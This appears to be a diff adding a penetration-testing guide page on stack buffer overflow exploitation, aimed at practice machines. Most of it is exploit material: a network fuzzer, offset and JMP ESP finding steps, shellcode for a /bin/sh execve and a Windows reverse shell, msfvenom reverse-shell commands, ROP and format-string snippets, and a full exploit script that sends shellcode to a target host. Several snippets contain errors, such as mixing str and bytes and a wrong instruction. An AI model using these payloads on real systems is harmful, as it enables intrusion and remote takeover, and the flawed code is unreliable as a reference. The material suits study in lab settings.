@@ -1,0 +1,378 @@
+---
+title: 'Buffer Overflow Exploitation'
+description: 'Classic buffer overflow exploitation techniques, shellcode development, and modern protections bypass'
+icon: 'memory-stick'
+---
+
+# Buffer Overflow Exploitation
+
+Buffer overflow vulnerabilities remain a fundamental exploitation technique in penetration testing. This guide covers classic buffer overflow exploitation, shellcode development, and modern protection bypass techniques.
+
+## Buffer Overflow Basics
+
+### Understanding the Stack
+
+Before exploiting buffer overflows, understand how the stack works:
+
+<Frame caption="Stack layout showing buffer overflow overwriting return address">
+  <img
+    src="/images/stack-buffer-overflow.png"
+    alt="Stack diagram showing local variables, saved frame pointer, return address, and how buffer overflow overwrites return address"
+  />
+</Frame>
+
+### Stack Layout
+
+```c
+// Vulnerable C code example
+void vulnerable_function(char *input) {
+    char buffer[64];           // Local buffer on stack
+    strcpy(buffer, input);     // No bounds checking
+    // Function returns here
+}
+
+int main(int argc, char **argv) {
+    vulnerable_function(argv[1]);
+    return 0;
+}
+```
+
+## Exploitation Process
+
+### 1. Fuzzing and Crash Analysis
+
+<Steps>
+<Step title="Identify the vulnerability">
+```python
+# Python fuzzing script
+import socket
+import sys
+
+def fuzz_target(ip, port):
+    buffer = ["A"]
+    counter = 100
+    
+    while len(buffer) <= 30:
+        buffer.append("A" * counter)
+        counter += 100
+    
+    for string in buffer:
+        print(f"Fuzzing with {len(string)} bytes")
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        try:
+            s.connect((ip, port))
+            s.send(string + b'\r\n')
+            s.close()
+        except:
+            print(f"Crash at {len(string)} bytes")
+            break
+
+fuzz_target('target-ip', 9999)
+```
+</Step>
+
+<Step title="Control the crash">
+```python
+# Pattern generation for offset finding
+# Generate unique pattern
+/usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l 2000
+
+# Send pattern and analyze crash
+# Note the value in EIP/EIP register
+
+# Find offset
+/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -q 39694438
+```
+</Step>
+</Steps>
+
+### 2. Controlling EIP
+
+```python
+# Exploit skeleton - controlling EIP
+import struct
+
+buffer = b"A" * 2006              # Padding to reach EIP
+buffer += struct.pack("<I", 0x42424242)  # Control EIP with BBBB
+buffer += b"C" * (3000 - len(buffer))    # Remaining buffer
+
+print(f"Buffer length: {len(buffer)}")
+```
+
+### 3. Finding Jump Address
+
+<AccordionGroup>
+<Accordion title="Using mona.py in Immunity Debugger">
+```bash
+# Find modules without protections
+!mona modules
+
+# Find JMP ESP instruction
+!mona find -type instr -s "jmp esp" -cm aslr=false,rebase=false,nx=false
+
+# Generate shellcode
+!mona shellcode -t exec -cmd "calc.exe"
+```
+</Accordion>
+
+<Accordion title="Manual address finding">
+```bash
+# Using objdump/objdump
+objdump -d vulnerable-program | grep jmp
+
+# Using ROPgadget
+ROPgadget --binary vulnerable-program --only "jmp|call"
+```
+</Accordion>
+</AccordionGroup>
+
+## Shellcode Development
+
+### Basic Shellcode
+
+<AccordionGroup>
+<Accordion title="Linux x86 execve(/bin/sh)">
+```assembly
+; 27 bytes Linux x86 execve shellcode
+; execve("/bin/sh", ["/bin/sh"], NULL)
+
+xor eax, eax        ; Clear EAX
+push eax            ; Push NULL
+push 0x68732f2f     ; Push "//sh"
+push 0x6e69622f     ; Push "/bin"
+mov ebx, esp        ; EBX = "/bin/sh"
+push eax            ; Push NULL
+push ebx            ; Push "/bin/sh"
+mov ecx, esp        ; ECX = ["/bin/sh"]
+cd                  ; Clear direction flag
+mov al, 11          ; execve syscall
+int 0x80            ; Execute syscall
+```
+</Accordion>
+
+<Accordion title="Windows x86 reverse shell">
+```assembly
+; Windows reverse shell shellcode
+; Connects back to attacker IP:port
+
+; Socket creation and connection
+xor eax, eax
+push eax
+push eax
+push eax
+mov al, 0x6a        ; socket()
+push eax
+inc eax             ; AF_INET = 2
+push eax
+push 0x0101017f     ; 127.1.1.1 (reversed)
+push 0x5c110102     ; port 4444 (reversed)
+mov esi, esp
+push eax            ; sizeof(sockaddr)
+push esi            ; sockaddr
+push eax            ; socket
+call ws2_32.connect
+```
+</Accordion>
+</AccordionGroup>
+
+### Generating Shellcode with msfvenom
+
+```bash
+# Linux reverse shell
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=attacker-ip LPORT=4444 -f python -b "\x00"
+
+# Windows reverse shell
+msfvenom -p windows/shell_reverse_tcp LHOST=attacker-ip LPORT=4444 -f python -b "\x00"
+
+# Bind shell
+msfvenom -p linux/x86/shell_bind_tcp LPORT=4444 -f c -b "\x00"
+```
+
+## Modern Protection Bypass
+
+### ASLR Bypass
+
+<Warning>
+**Note:** ASLR randomizes memory addresses, making exploitation more difficult.
+</Warning>
+
+```python
+# Information leak to defeat ASLR
+# Leak stack address or module base
+buffer = b"A" * 2006
+buffer += struct.pack("<I", leak_address)  # Leak memory address
+buffer += b"B" * 4
+```
+
+### DEP/NX Bypass
+
+<Info>
+**DEP (Data Execution Prevention)** prevents code execution from stack/heap.
+</Info>
+
+```python
+# ROP chain to bypass DEP
+# Use Return-Oriented Programming
+rop_chain = b""
+rop_chain += struct.pack("<I", pop_eax)     # pop eax; ret
+rop_chain += struct.pack("<I", 0x40)      # PAGE_EXECUTE_READWRITE
+rop_chain += struct.pack("<I", pop_ecx)   # pop ecx; ret
+rop_chain += struct.pack("<I", size)      # Size
+rop_chain += struct.pack("<I", virtualprotect)
+```
+
+### Stack Canaries
+
+<AccordionGroup>
+<Accordion title="Canary bypass techniques">
+```python
+# Information leak to read canary
+# Brute force canary byte by byte
+# Format string vulnerabilities
+# Race conditions
+```
+</Accordion>
+
+<Accordion title="Format string exploitation">
+```python
+# Leak stack canary
+payload = b"%7$p"  # Leak 7th stack value
+# Canary is usually at consistent offset
+```
+</Accordion>
+</AccordionGroup>
+
+## Practical Examples
+
+### Classic Stack Overflow
+
+```python
+#!/usr/bin/env python3
+import struct
+import socket
+
+# Target information
+RHOST = "target-ip"
+RPORT = 9999
+
+# Offset to EIP (found with pattern_offset)
+offset = 2006
+
+# JMP ESP address (found with mona)
+jmp_esp = 0x625011AF
+
+# Shellcode (msfvenom generated)
+shellcode = (
+    b"\xfc\x48\x83\xe4\xf0\xe8\xc0\x00\x00\x00\x41\x51\x41\x50\x52"
+    b"\x51\x56\x48\x31\xd2\x65\x48\x8b\x52\x60\x48\x8b\x52\x18\x48"
+    # ... shellcode continues
+)
+
+# Build exploit buffer
+buffer = b""
+buffer += b"A" * offset                    # Padding
+buffer += struct.pack("<I", jmp_esp)       # JMP ESP
+buffer += b"\x90" * 16                     # NOP sled
+buffer += shellcode                         # Shellcode
+buffer += b"C" * (3000 - len(buffer))      # Remaining buffer
+
+# Send exploit
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((RHOST, RPORT))
+s.send(buffer + b'\r\n')
+s.close()
+```
+
+### SEH (Structured Exception Handler) Overflow
+
+```python
+# SEH overflow exploit
+buffer = b"A" * 1006              # Buffer to SEH
+buffer += b"B" * 4                # nSEH (next SEH)
+buffer += b"C" * 4                # SEH handler
+buffer += b"D" * (5000 - len(buffer))
+
+# nSEH should point to jump over SEH
+# SEH should be POP POP RET address
+```
+
+## Debugging Techniques
+
+### Using GDB
+
+```bash
+# Debug with GDB
+gdb ./vulnerable-program
+(gdb) set disassembly-flavor intel
+(gdb) disassemble main
+(gdb) break *0x08048400
+(gdb) run $(python3 -c "print('A'*100)")
+(gdb) info registers
+(gdb) x/20x $esp
+```
+
+### Using Immunity Debugger
+
+```bash
+# Immunity Debugger commands
+!mona config -set workingfolder c:\logs\%p
+!mona findmsp
+!mona jmp -r esp
+!mona modules
+!mona bytearray
+```
+
+## Modern Mitigations
+
+<CardGroup cols={2}>
+<Card title="Stack Protections" icon="shield">
+- Stack canaries
+- Stack smashing protection
+- Safe stack
+</Card>
+
+<Card title="Memory Protections" icon="memory-stick">
+- ASLR (Address Space Layout Randomization)
+- DEP/NX (Data Execution Prevention)
+- PIE (Position Independent Executable)
+</Card>
+
+<Card title="Control Flow" icon="flow-chart">
+- CFG (Control Flow Guard)
+- ROP/JOP detection
+- Shadow stack
+</Card>
+
+<Card title="Compiler Protections" icon="code">
+- FORTIFY_SOURCE
+- Stack protector
+- Safe linking
+</Card>
+</CardGroup>
+
+## Practice Machines
+
+<CardGroup cols={3}>
+<Card title="Easy Buffer Overflow" icon="star" href="/writeups/easy-bof">
+  Brainpan, Overflow, Jeeves
+</Card>
+
+<Card title="Medium Buffer Overflow" icon="star" href="/writeups/medium-bof">
+  Optimum, Arctic, Bastard
+</Card>
+
+<Card title="Hard Buffer Overflow" icon="star" href="/writeups/hard-bof">
+  Buffer, Fuse, Multimaster
+</Card>
+</CardGroup>
+
+---
+
+**Key Takeaways:**
+- Understand stack layout and function calling conventions
+- Master pattern generation for offset calculation
+- Learn to find reliable jump addresses
+- Practice shellcode development and modification
+- Understand modern protections and bypass techniques
+
+**Next Steps:** Practice on vulnerable applications, study assembly language, and experiment with different exploitation techniques in controlled environments.
